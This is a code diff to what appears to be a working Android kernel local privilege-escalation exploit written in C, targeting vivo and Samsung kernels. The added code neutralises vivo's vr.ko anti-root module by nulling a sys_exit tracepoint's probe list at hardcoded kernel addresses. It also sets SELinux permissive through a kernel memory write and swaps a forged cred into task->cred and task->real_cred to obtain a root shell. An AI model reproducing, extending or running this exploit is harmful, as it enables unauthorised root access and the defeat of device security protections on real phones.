@@ -211,6 +211,10 @@ struct target_profile
      * 6.1/6.6/6.12.  `bytes_alloc` is always 8 bytes after `bytes_req`
      * and `ptr` is always 8 bytes after `call_site`. */
     unsigned long long alloc_req_off;
+    /* vivo anti-root (vr.ko): __tracepoint_sys_exit and the byte offset of
+     * its funcs list inside struct tracepoint. */
+    unsigned long long tp_sys_exit_static;
+    unsigned long long tp_funcs_off;
 };
 
 static struct target_profile g_cfg;
@@ -303,6 +307,8 @@ static char g_kernel[256] = "unknown";
  * caps are never touched by the erase.
  */
 #define FAKE_CRED_OFF (g_tgt->fake_cred_off)
+#define TP_SYS_EXIT_STATIC (g_tgt->tp_sys_exit_static)
+#define TP_FUNCS_OFF (g_tgt->tp_funcs_off)
 #define FAKE_CAPS_OFF (g_tgt->fake_caps_off)
 #define FAKE_SECURITY_OFF (g_tgt->fake_security_off)
 #define FAKE_USER_OFF (g_tgt->fake_user_off)
@@ -335,6 +341,8 @@ static void conf_defaults(void)
     g_cfg.fake_caps_off = 0x30;
     g_cfg.cred_cap_count = 5;
     g_cfg.fake_cred_off = 0x18;
+    g_cfg.tp_sys_exit_static = 0xffffffc00a3fcd80ULL;
+    g_cfg.tp_funcs_off = 0x40ULL;
     g_cfg.timer_alloc = 0x108;
     g_cfg.timer_node_off = 0x78;
     /* 6.1/6.6/6.12 put bytes_req 0x10 after call_site; 6.18 adds `name`. */
@@ -426,6 +434,9 @@ static void parse_conf_line(char *line)
     else if (!strcmp(key, "selinux_state")) g_cfg.selinux_state_static = num;
     else if (!strcmp(key, "panic_on_warn")) g_cfg.panic_on_warn_static = num;
     else if (!strcmp(key, "task_cred_off")) g_cfg.task_cred_off = num;
+    else if (!strcmp(key, "tp_sys_exit_static"))
+        g_cfg.tp_sys_exit_static = num;
+    else if (!strcmp(key, "tp_funcs_off")) g_cfg.tp_funcs_off = num;
     else if (!strcmp(key, "copy_process_low21")) g_cfg.copy_process_low21 = num;
     else if (!strcmp(key, "task_alloc_bytes")) g_cfg.task_alloc_bytes = num;
     else if (!strcmp(key, "fullcap")) g_cfg.fullcap = num;
@@ -685,6 +696,7 @@ static int g_samsung_stage;
 static int g_probe;
 static int g_selinux_target; /* single write goes to selinux_state */
 static unsigned long long g_child_task;
+static unsigned long long g_write_value;
 /* pty plumbing: the parent keeps the master, the child gets the slave as
  * fd 9 and the parent relays master <-> terminal.  The child's stdout no
  * longer has to be inherited correctly for its output to be seen. */
@@ -3531,7 +3543,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
         }
         else
         {
-            build_payload(payload, off, 0, target);
+            build_payload(payload, off, g_write_value, target);
         }
         slab_usage("pre-exec");
         logf("[+] plant%d mode=%s V=%#llx node=%#llx fake=%#llx target=%#llx "
@@ -4224,19 +4236,36 @@ static int wait_child_main(const char *mode, int samsung)
      * A gid change to 0 from a non-zero gid would otherwise drop the
      * capability sets across execve() via cap_bprm's setgid downgrade.
      */
-    errno = 0;
+    /*
+     * The uid/gid block was zeroed in the kernel, so setresgid(0) and
+     * setuid(0) would be no-ops -- but they still run commit_creds(), and
+     * vivo's vr.ko hooks commit_creds to tag any task that owns uid 0 and
+     * kills it from a sys_exit probe later on.  Skipping the two calls
+     * removes the tag completely.
+     */
+    if (rep.uid == 0 && rep.euid == 0)
     {
-        long sg = syscall(SYS_setresgid, 0, 0, 0);
-
-        logf("[child] B setresgid(0)=%ld errno=%d\n", sg, errno);
-        child_note("C-setresgid");
+        rep.setuid_ret = 0;
+        rep.setuid_errno = 0;
+        logf("[child] B/C setresgid+setuid skipped (already uid 0)\n");
+        child_note("C-skip");
     }
-    errno = 0;
-    rep.setuid_ret = (int)syscall(SYS_setuid, 0);
-    rep.setuid_errno = errno;
-    logf("[child] C setuid(0)=%d errno=%d\n", rep.setuid_ret,
-         rep.setuid_errno);
-    child_note("D-setuid");
+    else
+    {
+        errno = 0;
+        {
+            long sg = syscall(SYS_setresgid, 0, 0, 0);
+
+            logf("[child] B setresgid(0)=%ld errno=%d\n", sg, errno);
+            child_note("C-setresgid");
+        }
+        errno = 0;
+        rep.setuid_ret = (int)syscall(SYS_setuid, 0);
+        rep.setuid_errno = errno;
+        logf("[child] C setuid(0)=%d errno=%d\n", rep.setuid_ret,
+             rep.setuid_errno);
+        child_note("D-setuid");
+    }
     {
         uid_t ru = 0, eu = 0, su = 0;
 
@@ -4315,6 +4344,49 @@ static int wait_child_main(const char *mode, int samsung)
     }
     logf("[-] shell exec failed errno=%d\n", errno);
     _exit(5);
+}
+
+/*
+ * vivo anti-root neutralisation.
+ *
+ * vr.ko hooks android_rvh_commit_creds, tags every task that owns uid 0 and
+ * kills it later from a __tracepoint_sys_exit probe.  Writing NULL into that
+ * tracepoint's funcs list disables every sys_exit probe for the rest of the
+ * boot.  The public PD2571 chain (same 6.1.x-android14-11-maybe-dirty
+ * kernel line) uses exactly this one store and verified it end to end.
+ *
+ * struct tracepoint on this kernel (BTF): name@0x00 key@0x08
+ * static_call_key@0x18 static_call_tramp@0x20 iterator@0x28 regfunc@0x30
+ * unregfunc@0x38 funcs@0x40, sizeof 0x48.  6.6 inserted probestub and moved
+ * funcs to 0x48, so this offset is build specific.
+ */
+static int defeat_vr(unsigned char *raw)
+{
+    unsigned long long target;
+    struct plant_res r;
+    int ok = 0;
+
+    if (!g_slide)
+    {
+        logf("[-] vr: no KASLR slide\n");
+        return -1;
+    }
+    target = TP_SYS_EXIT_STATIC + g_slide + TP_FUNCS_OFF;
+    logf("[+] vr: nulling __tracepoint_sys_exit.funcs at %#llx\n", target);
+    for (int a = 0; a < 8 && !ok; a++)
+    {
+        memset(&r, 0, sizeof(r));
+        pool_reset();
+        logf("[+] vr attempt %d/8\n", a + 1);
+        run_plant(target, 1, 0, &r, raw);
+        if (r.ok)
+            ok = 1;
+    }
+    if (ok)
+        logf("[+] vr: sys_exit probes neutralized\n");
+    else
+        logf("[-] vr: write missed 8 times\n");
+    return ok ? 0 : -1;
 }
 
 static void detect_device(void)
@@ -4585,6 +4657,16 @@ int main(int argc, char **argv)
         return 1;
     }
     logf("[+] child=%d cred=%#llx target=%#llx\n", C, R, R + 8);
+    /*
+     * The child holds its own copy of the pty slave (fd 9).  Drop ours, or
+     * the master never reports EOF and the relay would keep spinning after
+     * the shell exits.
+     */
+    if (g_pty_slave >= 0)
+    {
+        close(g_pty_slave);
+        g_pty_slave = -1;
+    }
     if (leak_only)
     {
         close(go_fd);
@@ -4662,6 +4744,14 @@ int main(int argc, char **argv)
          * 0; the capability words at 0x28.. are 0, so that target is
          * benign as well.
          */
+        /*
+         * Turn off vivo's anti-root first.  Without this the child can
+         * become uid 0 and still be killed by vr.ko from its sys_exit
+         * probe, which shows up here as a missing child report.
+         */
+        if (defeat_vr(raw))
+            logf("[!] vr bypass missed; continuing anyway\n");
+
         unsigned long long zoff[5];
         int zidx[5];
         int nz = 0;
@@ -4768,6 +4858,30 @@ int main(int argc, char **argv)
          * truth: retry the cred swap until the child really runs as uid 0.
          */
         {
+            unsigned long long fake_addr;
+
+            /*
+             * SELinux has to be permissive before the child acts: the
+             * forged cred carries a blob we filled ourselves and it does
+             * not land in selinux's slot of the stacked LSM blob, so an
+             * enforcing kernel makes every child syscall fail and the
+             * report never reaches the parent.  state-7 (not state) keeps
+             * the initialized flag and the policycap bytes intact.
+             */
+            if (!g_slide)
+                park_forever("no KASLR slide");
+            if (stage_write(SELINUX_STATE_STATIC + g_slide - 7, 0, "selinux",
+                            raw, NULL))
+            {
+                logf("[!] selinux permissive write missed; continuing\n");
+            }
+            else
+            {
+                logf("[+] SELinux permissive set\n");
+            }
+            if (defeat_vr(raw))
+                logf("[!] vr bypass missed; continuing anyway\n");
+
             /*
              * One swap up front.  /proc/<pid>/status reports real_cred, a
              * different pointer than task->cred, so the old /proc check
@@ -4778,8 +4892,29 @@ int main(int argc, char **argv)
             if (stage_write(g_child_task + OFF_TASK_CRED, 2, "fake_cred",
                             raw, &fc))
                 park_forever("fake cred write failed");
-            logf("[+] fake cred A=%#llx written to task->cred=%#llx\n", fc.A,
-                 g_child_task + OFF_TASK_CRED);
+            fake_addr = fc.A;
+            logf("[+] fake cred A=%#llx written to task->cred=%#llx\n",
+                 fake_addr, g_child_task + OFF_TASK_CRED);
+
+            /*
+             * task->real_cred must point at the very same struct.
+             * /proc/<pid>/status reports real_cred, and commit_creds()
+             * carries BUG_ON(task->cred != task->real_cred) on this
+             * kernel, so a half done swap looks like "the write never
+             * landed" and kills the child inside the kernel.
+             */
+            g_write_value = fake_addr;
+            if (stage_write(g_child_task + OFF_TASK_CRED - 8, 3,
+                            "fake_realcred", raw, NULL))
+                park_forever("fake real_cred write failed");
+            g_write_value = 0;
+            logf("[+] task->real_cred=%#llx now points at %#llx\n",
+                 g_child_task + OFF_TASK_CRED - 8, fake_addr);
+
+            /* rb_erase dirties the fake cred's uid word; repair it. */
+            if (stage_write(fake_addr + CRED_UID_OFF, 0, "fake_uid", raw,
+                            NULL))
+                park_forever("fake uid fix failed");
         }
         logf("[+] fake cred A=%#llx selinux_state=%#llx\n", fc.A,
              SELINUX_STATE_STATIC + g_slide);
